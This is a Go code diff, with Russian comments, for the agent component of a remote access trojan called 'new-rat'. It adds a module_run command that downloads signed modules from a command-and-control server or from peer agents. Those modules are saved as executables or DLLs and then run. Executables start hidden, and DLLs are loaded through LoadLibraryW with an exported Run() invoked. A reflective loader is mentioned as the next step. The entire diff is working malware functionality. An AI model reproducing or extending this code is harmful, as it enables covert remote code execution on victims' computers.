@@ -7,6 +7,7 @@ package agent
 
 import (
 	"bytes"
+	"context"
 	"crypto/ed25519"
 	"encoding/base64"
 	"encoding/hex"
@@ -15,12 +16,15 @@ import (
 	"fmt"
 	"log"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"sort"
 	"strconv"
 	"strings"
 	"sync"
+	"syscall"
 	"time"
+	"unsafe"
 
 	"github.com/P0leno/new-rat/agent/internal/blake3"
 	"github.com/P0leno/new-rat/agent/internal/c2"
@@ -30,6 +34,7 @@ import (
 type moduleInfo struct {
 	ID      string
 	Version string
+	Kind    string
 	Size    int64
 	Tree    string
 	Have    [][]byte // валидные чанки по индексу
@@ -72,7 +77,7 @@ func (m *moduleMgr) dump() []map[string]any {
 		}
 		out = append(out, map[string]any{
 			"id": md.ID, "version": md.Version, "size": md.Size,
-			"chunks": have, "saved": md.Saved, "serving": md.Serving, "error": md.LastErr,
+			"chunks": have, "saved": md.Saved, "serving": md.Serving, "error": md.LastErr, "kind": md.Kind,
 		})
 	}
 	sort.Slice(out, func(i, j int) bool { return out[i]["id"].(string) < out[j]["id"].(string) })
@@ -119,23 +124,34 @@ func verifyManifest(m *c2.ModuleManifest) error {
 	raw, err := json.Marshal(struct {
 		ChunkSize int    `json:"chunk_size"`
 		Chunks    int    `json:"chunks"`
+		Kind      string `json:"kind"`
 		ModuleID  string `json:"module_id"`
 		Name      string `json:"name"`
 		Pub       string `json:"pub"`
 		Size      int64  `json:"size"`
 		TreeHash  string `json:"tree_hash"`
 		Version   string `json:"version"`
-	}{m.ChunkSize, m.Chunks, m.ModuleID, m.Name, m.Pub, m.Size, m.TreeHash, m.Version})
+	}{m.ChunkSize, m.Chunks, m.Kind, m.ModuleID, m.Name, m.Pub, m.Size, m.TreeHash, m.Version})
 	if err != nil {
 		return err
 	}
 	if !ed25519.Verify(pub, raw, sig) {
 		return errors.New("manifest: подпись не сходится")
 	}
-	if len(m.Hashes) != m.Chunks {
-		return errors.New("manifest: хэшей не столько же, сколько чанков")
-	}
 	return nil
+}
+
+// manifestHashes — разбор base64-списка хэшей из подписанного манифеста.
+func manifestHashes(m *c2.ModuleManifest) ([]string, error) {
+	raw, err := base64.StdEncoding.DecodeString(m.Hashes)
+	if err != nil {
+		return nil, errors.New("manifest: hashes")
+	}
+	var hashes []string
+	if err := json.Unmarshal(raw, &hashes); err != nil || len(hashes) != m.Chunks {
+		return nil, errors.New("manifest: хэшей не столько же, сколько чанков")
+	}
+	return hashes, nil
 }
 
 // ensure скачивает модуль: чанки у сервера, при их отсутствии — у сидов-агентов.
@@ -156,11 +172,15 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 	if err := verifyManifest(&meta.Manifest); err != nil {
 		return nil, err
 	}
+	hashes, err := manifestHashes(&meta.Manifest)
+	if err != nil {
+		return nil, err
+	}
 	// прежняя попытка: докачиваем только недостающее
 	m.mu.Lock()
 	if m.mods[moduleID] == nil {
 		m.mods[moduleID] = &moduleInfo{
-			ID: meta.Manifest.ModuleID, Version: meta.Manifest.Version,
+			ID: meta.Manifest.ModuleID, Version: meta.Manifest.Version, Kind: meta.Manifest.Kind,
 			Size: meta.Manifest.Size, Tree: meta.Manifest.TreeHash,
 			Have: make([][]byte, meta.Manifest.Chunks),
 		}
@@ -175,7 +195,7 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 		if have != nil {
 			continue
 		}
-		want := meta.Manifest.Hashes[i]
+		want := hashes[i]
 		var data []byte
 		var ferr error
 		// 1) у сервера
@@ -217,8 +237,9 @@ func (m *moduleMgr) ensure(client *c2.Client, agentID, moduleID string) ([]byte,
 		md.LastErr = "размер не сходится"
 		return nil, errors.New(md.LastErr)
 	}
-	if err := os.MkdirAll(dir, 0700); err == nil {
-		_ = os.WriteFile(filepath.Join(dir, moduleID+".bin"), buf.Bytes(), 0600)
+	if err := writeLocal(dir, moduleID, md.Kind, buf.Bytes()); err != nil {
+		md.LastErr = "запись: " + err.Error()
+		return nil, errors.New(md.LastErr)
 	}
 	md.Saved, md.Serving = true, true
 	// сообщаем серверу, что держим все чанки
@@ -259,4 +280,119 @@ func (m *moduleMgr) fetch(client *c2.Client, agentID string, args json.RawMessag
 		"sha256":    hex.EncodeToString(sum[:]),
 		"ms":        time.Since(start).Milliseconds(),
 	}, nil
+}
+
+// writeLocal — кэш на диске; exe получает .exe, dll — .dll.
+func writeLocal(dir, moduleID, kind string, data []byte) error {
+	if err := os.MkdirAll(dir, 0700); err != nil {
+		return err
+	}
+	name := moduleID + ".bin"
+	if kind == "exe" || kind == "dll" {
+		name = moduleID + "." + kind
+	}
+	return os.WriteFile(filepath.Join(dir, name), data, 0700)
+}
+
+// act — cmd=module_run: скачать (если нет) и выполнить модуль.
+func (m *moduleMgr) act(client *c2.Client, agentID string, args json.RawMessage) (map[string]any, error) {
+	var req struct {
+		ModuleID string `json:"module_id"`
+	}
+	if err := json.Unmarshal(args, &req); err != nil || req.ModuleID == "" {
+		return nil, errors.New("module_run: expected {module_id}")
+	}
+	meta, err := client.ModuleMeta(req.ModuleID)
+	if err != nil {
+		return nil, err
+	}
+	if err := verifyManifest(&meta.Manifest); err != nil {
+		return nil, err
+	}
+	data, err := m.ensure(client, agentID, req.ModuleID)
+	if err != nil {
+		return nil, err
+	}
+	out := map[string]any{"module_id": req.ModuleID, "kind": meta.Manifest.Kind}
+	start := time.Now()
+	switch meta.Manifest.Kind {
+	case "dll":
+		s, err := runDLL(data, req.ModuleID)
+		if err != nil {
+			return nil, err
+		}
+		out["output"] = s
+	case "exe", "":
+		s, code, err := runExe(data, req.ModuleID)
+		out["output"], out["exit"] = s, code
+		if err != nil {
+			out["note"] = err.Error()
+		}
+	default:
+		return nil, fmt.Errorf("module_run: неизвестный kind %q", meta.Manifest.Kind)
+	}
+	out["ms"] = time.Since(start).Milliseconds()
+	return out, nil
+}
+
+// runExe — модуль как процесс, вывод собирается до 64 КБ, таймаут 5 мин.
+func runExe(data []byte, moduleID string) (string, int, error) {
+	dir, err := os.MkdirTemp("", "newrat-mod-")
+	if err != nil {
+		return "", 0, err
+	}
+	defer os.RemoveAll(dir)
+	path := filepath.Join(dir, moduleID+".exe")
+	if err := os.WriteFile(path, data, 0700); err != nil {
+		return "", 0, err
+	}
+	ctx, cancel := context.WithTimeout(context.Background(), 5*time.Minute)
+	defer cancel()
+	cmd := exec.CommandContext(ctx, path)
+	cmd.SysProcAttr = hiddenAttr()
+	var buf bytes.Buffer
+	cmd.Stdout = &buf
+	cmd.Stderr = &buf
+	err = cmd.Run()
+	code := 0
+	if err != nil {
+		var ee *exec.ExitError
+		if errors.As(err, &ee) {
+			code = ee.ExitCode()
+			err = nil
+		}
+	}
+	if ctx.Err() == context.DeadlineExceeded {
+		err = errors.New("таймаут 5 мин")
+	}
+	return tailUTF8(buf.String(), maxShellOut), code, err
+}
+
+var procLoadLibraryW = syscall.NewLazyDLL("kernel32.dll").NewProc("LoadLibraryW")
+
+// runDLL — LoadLibrary + экспорт Run() (рефлективный лоадер — M5).
+func runDLL(data []byte, moduleID string) (string, error) {
+	dir, err := os.MkdirTemp("", "newrat-mod-")
+	if err != nil {
+		return "", err
+	}
+	// не удаляем каталог: DLL остаётся загруженной
+	path := filepath.Join(dir, moduleID+".dll")
+	if err := os.WriteFile(path, data, 0700); err != nil {
+		return "", err
+	}
+	p, err := syscall.UTF16PtrFromString(path)
+	if err != nil {
+		return "", err
+	}
+	h, _, callErr := procLoadLibraryW.Call(uintptr(unsafe.Pointer(p)))
+	if h == 0 {
+		return "", fmt.Errorf("LoadLibrary: %v", callErr)
+	}
+	proc, err := syscall.GetProcAddress(syscall.Handle(h), "Run")
+	if err != nil {
+		return fmt.Sprintf("загружена (без Run: %v)", err), nil
+	}
+	r1, _, _ := syscall.SyscallN(proc)
+	return fmt.Sprintf("загружена, Run() = %d", r1), nil
 }
